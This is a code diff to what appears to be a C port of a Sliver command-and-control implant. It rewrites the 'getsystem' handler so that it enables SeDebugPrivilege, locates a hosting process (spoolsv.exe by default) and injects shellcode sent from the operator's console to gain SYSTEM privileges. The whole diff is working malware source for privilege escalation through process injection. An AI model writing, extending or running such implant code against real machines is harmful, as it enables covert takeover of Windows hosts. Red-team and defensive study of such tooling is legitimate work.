@@ -126,11 +126,99 @@ int handle_make_token(const sliver_envelope_t *req, sliver_buf_t *out) {
   return sliver_empty_response_encode(out, NULL);
 }
 
-int handle_getsystem(const sliver_envelope_t *req, sliver_buf_t *out) {
-  (void)req;
-  if (sliver_get_system() != 0) {
-    return sliver_empty_response_encode(out, "getsystem: named-pipe impersonation failed");
+/* InvokeGetSystemReq{Data=1 bytes, HostingProcess=2 string, Request=9}. */
+static int getsystem_decode(const void *data, size_t len, const uint8_t **payload,
+                           size_t *payload_len, char *hosting, size_t hosting_cap) {
+  sliver_reader_t r;
+  uint32_t field, wire;
+  int rc;
+
+  *payload = NULL;
+  *payload_len = 0;
+  hosting[0] = 0;
+  sliver_reader_init(&r, data, len);
+  while ((rc = sliver_reader_next(&r, &field, &wire)) == 0) {
+    if (field == 1 && wire == 2) {
+      if (sliver_reader_bytes(&r, payload, payload_len) != 0) {
+        return -1;
+      }
+    } else if (field == 2 && wire == 2) {
+      if (sliver_reader_string(&r, hosting, hosting_cap) != 0) {
+        return -1;
+      }
+    } else if (sliver_reader_skip(&r, wire) != 0) {
+      return -1;
+    }
   }
+  return 0;
+}
+
+static uint32_t getsystem_find_pid(const char *exe) {
+  sliver_proc_t *procs = NULL;
+  size_t count = 0;
+  size_t i;
+  uint32_t pid = 0;
+
+  if (sliver_proc_list(&procs, &count) != 0) {
+    return 0;
+  }
+  for (i = 0; i < count; ++i) {
+    const char *name = procs[i].exe;
+    const char *base = name;
+    const char *p;
+    for (p = name; *p != 0; ++p) {
+      if (*p == '\\' || *p == '/') {
+        base = p + 1;
+      }
+    }
+    if (sliver_exe_name_equal(base, exe) != 0) {
+      pid = (uint32_t)procs[i].pid;
+      break;
+    }
+  }
+  sliver_proc_free(procs);
+  return pid;
+}
+
+int handle_getsystem(const sliver_envelope_t *req, sliver_buf_t *out) {
+  const uint8_t *payload = NULL;
+  size_t payload_len = 0;
+  char hosting[128];
+  char err[384];
+  uint32_t pid;
+
+  if (getsystem_decode(req->data, req->data_len, &payload, &payload_len, hosting, sizeof(hosting)) !=
+      0) {
+    return sliver_empty_response_encode(out, "getsystem: malformed request");
+  }
+  if (payload == NULL || payload_len == 0) {
+    /* The console builds a fresh implant from the session config and sends it as the payload;
+     * without it there is nothing to run as SYSTEM. */
+    return sliver_empty_response_encode(out, "getsystem: no payload from the console");
+  }
+  if (hosting[0] == 0) {
+    (void)snprintf(hosting, sizeof(hosting), "spoolsv.exe");
+  }
+  if (sliver_priv_enable("SeDebugPrivilege") != 0) {
+    (void)snprintf(err, sizeof(err),
+                   "getsystem: SeDebugPrivilege unavailable (win32 %lu); run the implant as an "
+                   "administrator",
+                   sliver_token_last_error());
+    return sliver_empty_response_encode(out, err);
+  }
+  pid = getsystem_find_pid(hosting);
+  if (pid == 0) {
+    /* The Go implant silently returns success when nothing matches, which looks like a broken
+     * button; say it instead. */
+    (void)snprintf(err, sizeof(err), "getsystem: hosting process '%s' not found", hosting);
+    return sliver_empty_response_encode(out, err);
+  }
+  if (sliver_inject_shellcode(pid, payload, payload_len, 0) != 0) {
+    (void)snprintf(err, sizeof(err), "getsystem: injection into %s (pid %lu) failed",
+                   hosting, (unsigned long)pid);
+    return sliver_empty_response_encode(out, err);
+  }
+  LOG_DEBUG("getsystem: payload injected into %s (pid %lu)", hosting, (unsigned long)pid);
   return sliver_empty_response_encode(out, NULL);
 }
 
